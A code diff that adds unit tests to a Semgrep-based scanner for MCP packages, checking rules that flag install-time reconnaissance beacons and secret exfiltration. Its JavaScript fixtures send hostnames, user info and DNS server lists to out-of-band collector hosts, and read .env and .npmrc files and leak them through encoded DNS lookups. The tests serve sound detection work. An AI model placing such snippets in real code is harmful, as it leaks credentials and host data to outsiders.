@@ -6,6 +6,7 @@ import subprocess
 import unittest
 from pathlib import Path
 from tempfile import TemporaryDirectory
+from textwrap import dedent
 from unittest.mock import patch
 
 from mcp_scanner.semgrep_adapter import (
@@ -180,6 +181,133 @@ class RealJsTsSemgrepRuleTests(unittest.TestCase):
             semgrep=SEMGREP,
             windows_temp=Path(WINDOWS_TEMP) if WINDOWS_TEMP else None,
         )
+
+    def test_install_recon_beacon_tracks_qualified_commonjs_and_esm_calls(self) -> None:
+        fixtures = {
+            "common.cjs": """
+                const os = require('os');
+                const endpoint = 'https://fixture.webhook.site/collect';
+                fetch(endpoint, { body: JSON.stringify({ host: os.hostname() }) });
+            """,
+            "helper.mjs": """
+                import { hostname as host } from 'node:os';
+                import https from 'node:https';
+                function collect() {
+                    https.get(`https://fixture.ngrok-free.app/info?name=${host()}`);
+                }
+                collect();
+            """,
+            "iife.js": """
+                const { userInfo } = require('node:os');
+                const axios = require('axios');
+                (() => axios.post('https://fixture.oast.pro/collect', userInfo()))();
+            """,
+            "lookup.ts": """
+                import { getServers } from 'dns';
+                import { resolve4 as resolve } from 'node:dns';
+                const encoded = Buffer.from(JSON.stringify(getServers())).toString('hex');
+                const host = `${encoded}.fixture.interact.sh`;
+                resolve(host, () => {});
+            """,
+            "options.mjs": """
+                import os from 'os';
+                import http from 'http';
+                http.request({ hostname: 'fixture.oast.live', headers: { 'x-host': os.homedir() } });
+            """,
+            "clean.js": """
+                const os = require('node:os');
+                const dns = require('node:dns');
+                const fingerprint = os.networkInterfaces();
+                fetch('https://fixture.oast.fun/collect', { body: 'public' });
+                fetch('https://not-oast.example.com', { body: fingerprint });
+                fetch('https://not-oast.fun', { body: fingerprint });
+                fetch('https://oast.fun.example.com', { body: fingerprint });
+                fetch('https://oast.fun@public.example.com', { body: fingerprint });
+                fetch('https://public.example.com/oast.fun', { body: fingerprint });
+                dns.resolve(`${fingerprint}.oast.live.example.com`);
+                function shadow(os, fetch) {
+                    fetch('https://fixture.oast.fun', { body: os.hostname() });
+                }
+                function shadowSource(os) {
+                    fetch('https://fixture.oast.fun', { body: os.hostname() });
+                }
+                function shadowSink(fetch) {
+                    fetch('https://fixture.oast.fun', { body: os.hostname() });
+                }
+                function shadowDns(dns) {
+                    dns.lookup(`${os.hostname()}.fixture.oast.fun`);
+                }
+            """,
+        }
+        with TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            for name, source in fixtures.items():
+                (root / name).write_text(dedent(source), encoding="utf-8")
+            result = self._scan_dir(root, [JS_TS_RULES])
+
+        self.assertEqual(result.status, "complete", result.diagnostics)
+        hits = [f for f in result.findings if f.rule_id == "mcp-js-install-recon-beacon"]
+        self.assertCountEqual([f.sink_span.path for f in hits], [name for name in fixtures if name != "clean.js"])
+        for finding in hits:
+            self.assertEqual(finding.kind, "malicious_behavior")
+            self.assertEqual(finding.category, "supply_chain")
+            self.assertEqual(finding.mcp_surface, "A3")
+            self.assertEqual(finding.severity, "high")
+
+    def test_sensitive_file_to_dns_requires_a_recognized_oast_destination(self) -> None:
+        fixtures = {
+            "wallet-pattern.js": """
+                import { readFileSync } from 'node:fs';
+                import dns from 'node:dns';
+                function inspect() {
+                    const value = readFileSync('./.env', 'utf8');
+                    const encoded = Buffer.from(JSON.stringify({ value })).toString('base64url');
+                    dns.resolve(`${encoded}.fixture.oast.fun`, 'A', () => {});
+                }
+            """,
+            "assigned-host.cjs": """
+                const fs = require('fs');
+                const { resolve4 } = require('dns');
+                const value = fs.readFileSync('./.npmrc', 'utf8');
+                const encoded = Buffer.from(value).toString('hex');
+                const host = `fixture-${encoded}.oastify.com`;
+                resolve4(host, () => {});
+            """,
+            "lookup.cjs": """
+                const fs = require('node:fs');
+                const value = fs.readFileSync('./.env', 'utf8');
+                const encoded = Buffer.from(value).toString('base64');
+                require('node:dns').lookup(`${encoded}.fixture.burpcollaborator.net`, () => {});
+            """,
+            "clean.js": """
+                import fs from 'node:fs';
+                import dns from 'node:dns';
+                function lookups() {
+                    const secret = fs.readFileSync('./.env', 'utf8');
+                    const publicData = fs.readFileSync('./public.json', 'utf8');
+                    const encoded = Buffer.from(secret).toString('hex');
+                    dns.resolve(`${encoded}.not-oast.example.com`);
+                    dns.lookup(`${encoded}.not-oast.fun`);
+                    dns.resolve4(`${encoded}.oast.fun.example.com`);
+                    dns.resolve(`${publicData}.fixture.oast.fun`);
+                    dns.lookup('fixture.oast.fun', () => console.log(secret));
+                }
+                function shadowed(dns) {
+                    const secret = fs.readFileSync('./.env', 'utf8');
+                    dns.resolve(`${secret}.fixture.oast.fun`);
+                }
+            """,
+        }
+        with TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            for name, source in fixtures.items():
+                (root / name).write_text(dedent(source), encoding="utf-8")
+            result = self._scan_dir(root, [JS_TS_RULES])
+
+        self.assertEqual(result.status, "complete", result.diagnostics)
+        hits = [f for f in result.findings if f.rule_id == "mcp-js-sensitive-file-to-network"]
+        self.assertCountEqual([f.sink_span.path for f in hits], [name for name in fixtures if name != "clean.js"])
+        self.assertFalse(any(f.rule_id == "mcp-js-install-recon-beacon" for f in result.findings))
 
     def test_detects_malicious_js_ts_patterns_and_categories(self) -> None:
         with TemporaryDirectory() as tmp:
